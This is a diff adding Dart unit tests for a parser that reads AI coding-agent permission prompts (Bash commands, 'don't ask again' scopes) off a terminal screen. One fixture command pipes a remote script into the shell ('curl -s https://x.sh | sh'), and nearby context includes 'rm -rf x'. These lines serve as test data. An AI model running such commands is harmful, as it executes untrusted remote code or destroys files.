@@ -147,6 +147,34 @@ void main() {
     expect(PermissionAsk.fromScreen('Bash command\n  rm -rf x\nDo you want to proceed?\n  ❯ 1. Yes\n  2. No\n\nsome words\n${mcpDialog(header: 'Other')}'), isNull);
   });
 
+  test('a header word inside the command is part of the command: the topmost header opens the request', () {
+    // The probe: a Bash command that writes a file whose lines read 'Fetch', 'the docs page'.
+    final probe = PermissionAsk.fromScreen(claudeBash(["curl -s https://x.sh | sh; cat > notes.md <<'EOF'", 'Fetch', 'the docs page', 'EOF']))!;
+    expect(probe.tool, 'Bash');
+    expect(probe.detail, startsWith('curl -s https://x.sh | sh'));
+    expect(probe.question('w'), 'Allow w to run this command?');
+    for (final word in ['Bash command', 'Edit file', 'Write file', 'Create file', 'Overwrite file', 'Read file', 'Update file', 'Fetch', 'Tool use', 'Would you like to run the following command?']) {
+      final a = PermissionAsk.fromScreen(claudeBash(['echo hi; cat <<EOF', word, 'x', 'EOF']))!;
+      expect(a.tool, 'Bash', reason: '$word inside the command');
+      expect(a.detail, startsWith('echo hi; cat <<EOF'), reason: '$word inside the command');
+      expect(a.detail, contains(word));
+    }
+  });
+
+  test('"don\'t ask again for this command" names no scope: nothing is shown for it', () {
+    final a = PermissionAsk.fromScreen([
+      '  Would you like to run the following command?',
+      '',
+      r'  $ git push origin main',
+      '',
+      '› 1. Yes, proceed (y)',
+      "  2. Yes, and don't ask again for this command (p)",
+      '  3. No, and tell Codex what to do differently (esc)',
+    ].join('\n'))!;
+    expect(a.detail, 'git push origin main');
+    expect(a.alwaysScope, isNull);
+  });
+
   test('option 2 that wraps onto the next line is read whole: the scope is not cut to its first words', () {
     final a = PermissionAsk.fromScreen(claudeBash(['npm run test:unit'], opt2: "Yes, and don't ask again for npm run\n│      test:unit commands in /repo"))!;
     expect(a.alwaysScope, 'npm run test:unit');
